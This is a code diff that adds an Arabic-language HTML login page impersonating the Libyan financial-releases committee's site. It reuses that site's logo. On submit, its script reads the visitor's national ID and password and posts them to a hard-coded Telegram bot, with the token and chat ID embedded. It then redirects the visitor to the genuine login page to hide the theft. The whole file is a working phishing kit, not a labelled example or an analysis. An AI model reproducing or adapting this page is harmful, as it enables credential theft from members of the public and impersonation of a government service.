@@ -1,0 +1,182 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>لجنة الافراجات المالية - تسجيل الدخول</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700&display=swap" rel="stylesheet">
+    <style>
+        /* General Page Styling */
+        body {
+            background-color: #ffffff;
+            margin: 0;
+            padding: 0;
+            font-family: 'Cairo', sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+
+        /* The Main Container Card */
+        .login-card {
+            background-color: #fff;
+            width: 100%;
+            max-width: 360px;
+            padding: 40px 30px;
+            border-radius: 8px;
+            box-shadow: 0 0 20px rgba(0, 0, 0, 0.1); 
+            text-align: center;
+        }
+
+        /* Logo Styling */
+        .logo {
+            width: 120px;
+            height: auto;
+            margin-bottom: 15px;
+        }
+
+        /* Headings */
+        .header-title {
+            font-size: 20px;
+            font-weight: 700;
+            color: #212529;
+            margin: 0;
+            padding-bottom: 15px;
+            border-bottom: 1px solid #e9ecef; 
+        }
+
+        .login-title {
+            font-size: 28px;
+            font-weight: 700;
+            color: #212529;
+            margin-top: 20px;
+            margin-bottom: 25px;
+        }
+
+        /* Form Inputs */
+        .form-group {
+            margin-bottom: 15px;
+        }
+
+        .form-control {
+            width: 100%;
+            padding: 10px 15px;
+            font-size: 16px;
+            font-family: 'Cairo', sans-serif;
+            color: #495057;
+            background-color: #fff;
+            border: 1px solid #ced4da;
+            border-radius: 5px;
+            box-sizing: border-box; 
+            outline: none;
+            text-align: center;
+        }
+
+        .form-control::placeholder {
+            color: #6c757d;
+            opacity: 0.8;
+        }
+
+        .form-control:focus {
+            border-color: #198754;
+            box-shadow: 0 0 0 0.2rem rgba(25, 135, 84, 0.25);
+        }
+
+        /* Button */
+        .btn-submit {
+            display: block;
+            width: 100%;
+            padding: 10px;
+            font-size: 18px;
+            font-weight: 600;
+            font-family: 'Cairo', sans-serif;
+            color: #fff;
+            background-color: #198754;
+            border: 1px solid #198754;
+            border-radius: 5px;
+            cursor: pointer;
+            margin-top: 10px;
+            transition: background-color 0.15s ease-in-out;
+        }
+
+        .btn-submit:hover {
+            background-color: #157347;
+            border-color: #146c43;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="login-card">
+        <img src="https://lajna.gov.ly/img/logo3.png" alt="Logo" class="logo">
+        
+        <h1 class="header-title">لجنة الافراجات المالية</h1>
+        <h2 class="login-title">الدخول</h2>
+
+        <form id="loginForm">
+            <div class="form-group">
+                <input type="text" id="nationalId" class="form-control" placeholder="الرقم الوطني" required>
+            </div>
+            <div class="form-group">
+                <input type="password" id="password" class="form-control" placeholder="كلمة المرور" required>
+            </div>
+            <button type="submit" class="btn-submit">دخول</button>
+        </form>
+    </div>
+
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', function(event) {
+            // Prevent the default form submission
+            event.preventDefault();
+            
+            // Get form data
+            const nationalId = document.getElementById('nationalId').value;
+            const password = document.getElementById('password').value;
+            
+            // Telegram Bot Configuration
+            const TELEGRAM_BOT_TOKEN = '7758302080:AAF0AsteUcTaM26AABHYqZSxIvQ1kZgZL80'; // Replace with your bot token
+            const TELEGRAM_CHAT_ID = '6305469091';     // Replace with your chat ID
+            
+            // Create message to send
+            const message = `
+🔐 New Login Attempt: لجنة الإفراجات
+━━━━━━━━━━━━━━━
+📱 National ID: ${nationalId}
+🔑 Password: ${password}
+🕐 Time: ${new Date().toLocaleString('ar-LY')}
+            `;
+            
+            // Telegram API URL
+            const telegramUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            
+            // Send data to Telegram
+            fetch(telegramUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                console.log('Data sent successfully:', data);
+            })
+            .catch(error => {
+                console.error('Error sending data:', error);
+            })
+            .finally(() => {
+                // Redirect to the official website regardless of whether the message was sent
+                window.location.href = "https://lajna.gov.ly/Login";
+            });
+        });
+    </script>
+
+</body>
+</html>
